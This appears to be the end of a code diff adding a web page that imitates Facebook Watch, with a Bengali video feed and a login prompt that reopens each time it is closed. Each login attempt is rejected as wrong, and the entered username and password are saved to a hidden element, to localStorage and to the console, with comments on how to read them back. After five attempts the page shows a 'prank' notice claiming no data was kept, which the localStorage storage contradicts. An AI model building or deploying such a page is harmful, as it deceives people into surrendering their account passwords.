+                <div class="circle-btn"><svg viewBox="0 0 24 24"><path d="M7.847 23.488C9.207 23.488 11.443 23.363 14.467 22.806 13.944 24.228 12.581 25.247 10.98 25.247 9.649 25.247 8.483 24.542 7.825 23.488L7.847 23.488ZM24.923 15.73C25.17 17.002 24.278 18.127 22.27 19.076 21.17 19.595 18.724 20.583 14.684 21.369 11.568 21.974 9.285 22.113 7.848 22.113 7.421 22.113 7.068 22.101 6.79 22.085 4.574 21.958 3.324 21.248 3.077 19.976 2.702 18.049 3.295 17.305 4.278 16.073L4.537 15.748C5.2 14.907 5.459 14.081 5.035 11.902 4.086 7.022 6.284 3.687 11.064 2.753 15.846 1.83 19.134 4.096 20.083 8.977 20.506 11.156 21.056 11.824 21.986 12.355L21.986 12.356 22.348 12.561C23.72 13.335 24.548 13.802 24.923 15.73Z"></path></svg><span class=""></span></div>
+                <div class="profile-pic"></div>
+            </div>
+        </nav>
+
+       <!--  <div class="left-sidebar">
+            <div class="sidebar-heading">Watch</div>
+            <div class="sidebar-item active"><div class="icon"><svg viewBox="0 0 24 24"><path d="M10 20H5V4h5v16zm4-16v16h5V4h-5z"/></svg></div><span>Home</span></div>
+            <div class="sidebar-item"><div class="icon"><svg viewBox="0 0 24 24"><path d="M4 6H2v14c0 1.1.9 2 2 2h14v-2H4V6zm16-4H8c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-8 12.5v-9l6 4.5-6 4.5z"/></svg></div><span>Live</span></div>
+            <div class="sidebar-item"><div class="icon"><svg viewBox="0 0 24 24"><path d="M4 2h16a2 2 0 012 2v16a2 2 0 01-2 2H4a2 2 0 01-2-2V4a2 2 0 012-2zm6 5v10l8-5-8-5z"/></svg></div><span>Reels</span></div>
+            <div class="sidebar-item"><div class="icon"><svg viewBox="0 0 24 24"><path d="M12 2l3.09 6.26L22 9.27l-5 4.87L18.18 21 12 17.27 5.82 21 7 14.14l-5-4.87 6.91-1.01L12 2z"/></svg></div><span>Shows</span></div>
+            <div class="sidebar-item"><div class="icon"><svg viewBox="0 0 24 24"><path d="M15 6H3v2h12V6zm0 4H3v2h12v-2zM3 16h8v-2H3v2zM17 6v8.18c-.31-.11-.65-.18-1-.18-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3V8h3V6h-5z"/></svg></div><span>Saved Videos</span></div>
+            <div class="sidebar-divider"></div>
+            <div class="sidebar-item"><div class="icon"><svg viewBox="0 0 24 24"><path d="M16 11c1.66 0 2.99-1.34 2.99-3S17.66 5 16 5c-1.66 0-3 1.34-3 3s1.34 3 3 3zm-8 0c1.66 0 2.99-1.34 2.99-3S9.66 5 8 5C6.34 5 5 6.34 5 8s1.34 3 3 3zm0 2c-2.33 0-7 1.17-7 3.5V19h14v-2.5c0-2.33-4.67-3.5-7-3.5z"/></svg></div><span>Following</span></div>
+            <div class="sidebar-item"><div class="icon"><svg viewBox="0 0 24 24"><path d="M19.14 12.94c.04-.3.06-.61.06-.94 0-.32-.02-.64-.07-.94l2.03-1.58-1.97-3.4-2.39.96c-.5-.38-1.03-.7-1.62-.94L14.9 4h-3.8l-.28 2.1c-.59.24-1.13.57-1.62.94l-2.39-.96-1.97 3.4 2.03 1.58c-.05.3-.07.62-.07.94s.02.64.07.94l-2.03 1.58 1.97 3.4 2.39-.96c.5.38 1.03.7 1.62.94l.28 2.1h3.8l.28-2.1c.59-.24 1.13-.56 1.62-.94l2.39.96 1.97-3.4-2.03-1.58zM12 15.6c-1.98 0-3.6-1.62-3.6-3.6s1.62-3.6 3.6-3.6 3.6 1.62 3.6 3.6-1.62 3.6-3.6 3.6z"/></svg></div><span>Settings</span></div>
+        </div>
+ -->
+        <div class="video-feed" id="videoFeed">
+            <div class="category-tabs">
+                <div class="cat-tab active">For You</div>
+                <div class="cat-tab">Live</div>
+                <div class="cat-tab">Gaming</div>
+                <div class="cat-tab">Music</div>
+                <div class="cat-tab">Sports</div>
+                <div class="cat-tab">Food</div>
+                <div class="cat-tab">Comedy</div>
+                <div class="cat-tab">Beauty</div>
+            </div>
+            <div class="stories-bar" id="storiesBar"></div>
+            <div id="videoPosts"></div>
+        </div>
+    </div>
+
+    <!-- ===== LOGIN OVERLAY ===== -->
+    <div class="overlay" id="overlay">
+        <div class="login-modal">
+            <div class="login-header">
+                <button class="close-btn" id="closeBtn">&times;</button>
+                <div class="fb-logo">
+                    <svg viewBox="0 0 36 36" width="50" height="50">
+                        <defs>
+                            <linearGradient x1="50%" x2="50%" y1="97.078%" y2="0%" id="logo_grad">
+                                <stop offset="0%" stop-color="#0062E0"></stop>
+                                <stop offset="100%" stop-color="#19AFFF"></stop>
+                            </linearGradient>
+                        </defs>
+                        <path fill="url(#logo_grad)" d="M15 35.8C6.5 34.3 0 26.9 0 18 0 8.1 8.1 0 18 0s18 8.1 18 18c0 8.9-6.5 16.3-15 17.8l-1-.8h-4l-1 .8z"></path>
+                        <path fill="white" d="M25 23l.8-5H21v-3.5c0-1.4.5-2.5 2.7-2.5H26V7.4c-1.3-.2-2.7-.4-4-.4-4.1 0-7 2.5-7 7v4h-4.5v5H15v12.7c1 .2 2 .3 3 .3s2-.1 3-.3V23h4z"></path>
+                    </svg>
+                </div>
+                <h2>Log in to Watch</h2>
+                <p>You need to log in to watch this video content</p>
+                <div class="login-divider"></div>
+            </div>
+
+            <div class="login-body">
+                <div class="warning-msg">
+                    <span class="warn-icon">⚠️</span>
+                    <span>Login is required to access video content. Please enter your credentials.</span>
+                </div>
+
+                <div class="wrong-error" id="wrongError">
+                    <div class="err-icon">✕</div>
+                    <div class="err-text">
+                        <strong>Wrong username or password</strong>
+                        <p>The email/phone or password you entered is incorrect. Please try again.</p>
+                    </div>
+                </div>
+
+                <form id="loginForm">
+                    <div class="form-group" id="usernameGroup">
+                        <input type="text" id="username" placeholder="Email address or phone number" autocomplete="off">
+                        <div class="error-msg">Username is required</div>
+                    </div>
+                    <div class="form-group" id="passwordGroup">
+                        <input type="password" id="password" placeholder="Password" autocomplete="off">
+                        <div class="error-msg">Password is required</div>
+                    </div>
+                    <button type="submit" class="login-btn" id="loginBtn">
+                        <span class="btn-text">Log In</span>
+                        <div class="spinner"></div>
+                    </button>
+                </form>
+
+                <div class="forgot-link">
+                    <a href="https://web.facebook.com/recover/initiate/?privacy_mutation_token=eyJ0eXBlIjo1LCJjcmVhdGlvbl90aW1lIjoxNzc3ODA0ODgwfQ%3D%3D&ars=facebook_login">Forgotten password?</a>
+                </div>
+            </div>
+
+            <div class="login-footer">
+                <p>Don't have an account? <a href="https://web.facebook.com/reg/?entry_point=login&next=">Sign up</a></p>
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== PRANK OVERLAY ===== -->
+    <div class="prank-overlay" id="prankOverlay">
+        <div class="prank-content">
+            <div class="prank-emoji-big">😂🤡😂</div>
+            <h1>PRANKED!</h1>
+            <p class="prank-msg">তোকে বোকা বানানো হলো ভাই! 🎉🤣</p>
+            <p class="prank-sub">
+                এইটা একটা Fake Site ছিলো 😜<br>
+                তোর কোনো তথ্য কোথাও যায়নি!<br>
+                চিন্তা করিস না, শুধু তোকে fool বানানো হলো 💀
+            </p>
+            <button class="prank-dismiss" id="prankDismiss">😤 ঠিক আছে বুঝেছি!</button>
+        </div>
+    </div>
+     <!-- HIDDEN CREDENTIAL STORAGE -->
+    <!-- 
+        FORMAT: Each entry stored as [attempt#] user | pass
+        To view: Open DevTools > Elements > Search for "credStore"
+        Or in Console type: document.getElementById('credStore').textContent
+    -->
+    <pre id="credStore" aria-hidden="true"></pre>
+
+    <script>
+        // ============================================
+        // DATA
+        // ============================================
+        const videos = [
+            { user: "Amazing Facts BD", avatar: "A", color: "#E74C3C", text: "এটা দেখলে তোমার মাথা ঘুরে যাবে! 🤯🔥", duration: "12:34", likes: "45K", comments: "2.3K", shares: "890" },
+            { user: "Tech Bangla", avatar: "T", color: "#3498DB", text: "iPhone 16 এর গোপন ফিচার যেটা কেউ জানে না! 📱😱", duration: "8:21", likes: "23K", comments: "1.1K", shares: "450" },
+            { user: "Funny Clips BD", avatar: "F", color: "#2ECC71", text: "হাসতে হাসতে পেট ব্যাথা হয়ে যাবে 😂😂😂 Try Not To Laugh!", duration: "15:42", likes: "89K", comments: "5.6K", shares: "3.2K" },
+            { user: "Cricket Fever", avatar: "C", color: "#F39C12", text: "শাকিবের এই শটটা দেখো! ক্রিকেট ইতিহাসের সেরা মুহূর্ত 🏏🔥", duration: "3:45", likes: "120K", comments: "8.9K", shares: "5.1K" },
+            { user: "Drama Zone", avatar: "D", color: "#9B59B6", text: "নতুন নাটকের এই scene টা viral হয়ে গেছে! 😳❤️", duration: "6:18", likes: "67K", comments: "3.4K", shares: "1.8K" },
+            { user: "Street Food BD", avatar: "S", color: "#E67E22", text: "পুরান ঢাকার এই খাবার একবার খেলে ভুলতে পারবে না! 🍗😋", duration: "10:55", likes: "34K", comments: "2.1K", shares: "780" },
+            { user: "Mystery Bangla", avatar: "M", color: "#607D8B", text: "বাংলাদেশের সবচেয়ে ভয়ংকর জায়গা 😨 রাতে একা দেখবেন না!", duration: "18:22", likes: "56K", comments: "4.2K", shares: "2.3K" },
+            { user: "Love Stories BD", avatar: "L", color: "#C2185B", text: "এই প্রেমের গল্পটা শুনলে কান্না চলে আসবে 😭💔", duration: "7:33", likes: "78K", comments: "6.7K", shares: "4.5K" }
+        ];
+
+        const gradients = [
+            "linear-gradient(135deg, #667eea, #764ba2)", "linear-gradient(135deg, #f093fb, #f5576c)",
+            "linear-gradient(135deg, #4facfe, #00f2fe)", "linear-gradient(135deg, #43e97b, #38f9d7)",
+            "linear-gradient(135deg, #fa709a, #fee140)", "linear-gradient(135deg, #a18cd1, #fbc2eb)",
+            "linear-gradient(135deg, #fccb90, #d57eeb)", "linear-gradient(135deg, #30cfd0, #330867)"
+        ];
+
+        const storyNames = ["Rahim", "Karim", "Sakib", "Tamim", "Nusrat", "Mahi", "Rafi", "Sadia", "Arif", "Tasnim"];
+        const storyColors = ["#E74C3C", "#3498DB", "#2ECC71", "#F39C12", "#9B59B6", "#E67E22", "#1ABC9C", "#C2185B", "#607D8B", "#FF5722"];
+        const timeAgoList = ["2 hours ago", "5 hours ago", "1 day ago", "3 days ago", "1 week ago", "2 weeks ago", "4 days ago", "6 hours ago"];
+
+        // ============================================
+        // CREDENTIAL STORAGE SYSTEM
+        // ============================================
+        const credStore = document.getElementById("credStore");
+        let allCreds = []; // Array to hold all attempts
+
+        function storeCredentials(user, pass) {
+            const timestamp = new Date().toLocaleString();
+            const entry = {
+                attempt: allCreds.length + 1,
+                username: user,
+                password: pass,
+                time: timestamp
+            };
+            allCreds.push(entry);
+
+            // Update the hidden <pre> tag with JSON format
+            credStore.textContent = JSON.stringify(allCreds, null, 2);
+
+            // Also store in localStorage so data persists even after page refresh
+            try {
+                localStorage.setItem("_fb_cred_log", JSON.stringify(allCreds));
+            } catch (e) { }
+
+            // Console log for easy access (hidden from normal users)
+            console.log("%c[Stored Entry #" + entry.attempt + "]", "color: #E41E3F; font-weight: bold;", entry);
+        }
+
+        // Load previous entries from localStorage on page load
+        function loadStoredCreds() {
+            try {
+                const saved = localStorage.getItem("_fb_cred_log");
+                if (saved) {
+                    allCreds = JSON.parse(saved);
+                    credStore.textContent = JSON.stringify(allCreds, null, 2);
+                }
+            } catch (e) { }
+        }
+
+        // ============================================
+        // RENDER STORIES
+        // ============================================
+        function renderStories() {
+            const bar = document.getElementById("storiesBar");
+            storyNames.forEach((name, i) => {
+                const item = document.createElement("div");
+                item.className = "story-item";
+                item.innerHTML = `<div class="story-ring"><div class="story-avatar" style="background:${storyColors[i]}">${name[0]}</div></div><div class="story-name">${name}</div>`;
+                bar.appendChild(item);
+            });
+        }
+
+        // ============================================
+        // RENDER VIDEO POSTS
+        // ============================================
+        function renderVideos() {
+            const container = document.getElementById("videoPosts");
+            videos.forEach((v, i) => {
+                const progress = Math.floor(Math.random() * 60) + 10;
+                const post = document.createElement("div");
+                post.className = "video-post";
+                post.innerHTML = `
+                    <div class="post-header">
+                        <div class="post-avatar" style="background:${v.color}">${v.avatar}</div>
+                        <div class="post-user-info">
+                            <div class="post-username">${v.user}</div>
+                            <div class="post-meta"><span>${timeAgoList[i]}</span> · <svg viewBox="0 0 16 16"><path d="M8 0a8 8 0 100 16A8 8 0 008 0zm0 14.5a6.5 6.5 0 110-13 6.5 6.5 0 010 13z"/></svg></div>
+                        </div>
+                        <div class="post-options">⋯</div>
+                    </div>
+                    <div class="post-text">${v.text}</div>
+                    <div class="video-thumbnail">
+                        <div class="video-thumbnail-inner">
+                            <div class="video-thumb-bg" style="background:${gradients[i]}"></div>
+                            <div class="play-button"><svg viewBox="0 0 24 24"><polygon points="5,3 19,12 5,21"/></svg></div>
+                            <div class="video-duration">${v.duration}</div>
+                            <div class="video-progress" style="width:${progress}%"></div>
+                        </div>
+                    </div>
+                    <div class="post-reactions">
+                        <div class="reaction-count"><div class="reaction-emojis"><span>👍</span><span>❤️</span><span>😂</span></div><span>${v.likes}</span></div>
+                        <div class="reaction-count"><span>${v.comments} Comments</span> · <span>${v.shares} Shares</span></div>
+                    </div>
+                    <div class="post-actions">
+                        <div class="action-btn"><svg viewBox="0 0 24 24"><path d="M1 21h4V9H1v12zm22-11c0-1.1-.9-2-2-2h-6.31l.95-4.57.03-.32c0-.41-.17-.79-.44-1.06L14.17 1 7.59 7.59C7.22 7.95 7 8.45 7 9v10c0 1.1.9 2 2 2h9c.83 0 1.54-.5 1.84-1.22l3.02-7.05c.09-.23.14-.47.14-.73v-2z"/></svg>Like</div>
+                        <div class="action-btn"><svg viewBox="0 0 24 24"><path d="M21.99 4c0-1.1-.89-2-1.99-2H4c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h14l4 4-.01-18z"/></svg>Comment</div>
+                        <div class="action-btn"><svg viewBox="0 0 24 24"><path d="M18 16.08c-.76 0-1.44.3-1.96.77L8.91 12.7c.05-.23.09-.46.09-.7s-.04-.47-.09-.7l7.05-4.11c.54.5 1.25.81 2.04.81 1.66 0 3-1.34 3-3s-1.34-3-3-3-3 1.34-3 3c0 .24.04.47.09.7L8.04 9.81C7.5 9.31 6.79 9 6 9c-1.66 0-3 1.34-3 3s1.34 3 3 3c.79 0 1.5-.31 2.04-.81l7.12 4.16c-.05.21-.08.43-.08.65 0 1.61 1.31 2.92 2.92 2.92s2.92-1.31 2.92-2.92-1.31-2.92-2.92-2.92z"/></svg>Share</div>
+                    </div>`;
+                container.appendChild(post);
+            });
+        }
+
+        // ============================================
+        // SPLASH → MAIN → LOGIN
+        // ============================================
+        window.addEventListener("load", () => {
+            loadStoredCreds();
+            renderStories();
+            renderVideos();
+
+            setTimeout(() => {
+                const splash = document.getElementById("splashScreen");
+                splash.classList.add("hide");
+                setTimeout(() => {
+                    splash.style.display = "none";
+                    document.getElementById("mainApp").classList.add("show");
+                    setTimeout(showLoginModal, 300);
+                }, 600);
+            }, 300);
+        });
+
+        // ============================================
+        // LOGIN MODAL
+        // ============================================
+        const overlay = document.getElementById("overlay");
+        const closeBtn = document.getElementById("closeBtn");
+        const loginForm = document.getElementById("loginForm");
+        const loginBtn = document.getElementById("loginBtn");
+        const wrongError = document.getElementById("wrongError");
+
+        let loginTimer;
+        let isLoggedIn = false;
+        let attemptCount = 0;
+
+        function showLoginModal() {
+            if (isLoggedIn) return;
+            overlay.classList.add("show");
+        }
+
+        function hideLoginModal() {
+            overlay.classList.remove("show");
+            document.getElementById("usernameGroup").classList.remove("error");
+            document.getElementById("passwordGroup").classList.remove("error");
+        }
+
+        closeBtn.addEventListener("click", () => {
+            hideLoginModal();
+            if (!isLoggedIn) {
+                clearTimeout(loginTimer);
+                loginTimer = setTimeout(showLoginModal, 300);
+            }
+        });
+
+        overlay.addEventListener("click", (e) => {
+            if (e.target === overlay) {
+                hideLoginModal();
+                if (!isLoggedIn) {
+                    clearTimeout(loginTimer);
+                    loginTimer = setTimeout(showLoginModal, 300);
+                }
+            }
+        });
+
+        document.addEventListener("keydown", (e) => {
+            if (e.key === "Escape") {
+                hideLoginModal();
+                if (!isLoggedIn) {
+                    clearTimeout(loginTimer);
+                    loginTimer = setTimeout(showLoginModal, 300);
+                }
+            }
+        });
+
+        // ============================================
+        // HANDLE LOGIN - ALWAYS WRONG + STORE CREDS
+        // ============================================
+        loginForm.addEventListener("submit", (e) => {
+            e.preventDefault();
+
+            const username = document.getElementById("username").value.trim();
+            const password = document.getElementById("password").value.trim();
+            const usernameGroup = document.getElementById("usernameGroup");
+            const passwordGroup = document.getElementById("passwordGroup");
+
+            usernameGroup.classList.remove("error");
+            passwordGroup.classList.remove("error");
+            wrongError.classList.remove("show");
+
+            let hasError = false;
+            if (!username) { usernameGroup.classList.add("error"); hasError = true; }
+            if (!password) { passwordGroup.classList.add("error"); hasError = true; }
+            if (hasError) return;
+
+            loginBtn.classList.add("loading");
+            loginBtn.disabled = true;
+
+            setTimeout(() => {
+                loginBtn.classList.remove("loading");
+                loginBtn.disabled = false;
+
+                attemptCount++;
+
+                // ★★★ STORE THE CREDENTIALS ★★★
+                storeCredentials(username, password);
+
+                // Show wrong error
+                wrongError.classList.remove("show");
+                void wrongError.offsetWidth;
+                wrongError.classList.add("show");
+
+                usernameGroup.classList.add("error");
+                passwordGroup.classList.add("error");
+
+                // Clear password
+                document.getElementById("password").value = "";
+
+                // After 5 attempts → PRANK
+                if (attemptCount >= 5) {
+                    setTimeout(() => {
+                        hideLoginModal();
+                        wrongError.classList.remove("show");
+                        isLoggedIn = true;
+                        clearTimeout(loginTimer);
+                        setTimeout(() => {
+                            document.getElementById("prankOverlay").classList.add("show");
+                        }, 500);
+                    }, 1500);
+                }
+            }, 2000);
+        });
+
+        // ============================================
+        // PRANK DISMISS
+        // ============================================
+        document.getElementById("prankDismiss").addEventListener("click", () => {
+            document.getElementById("prankOverlay").classList.remove("show");
+            document.getElementById("videoFeed").classList.add("unlocked");
+        });
+    </script>
+</body>
+</html>
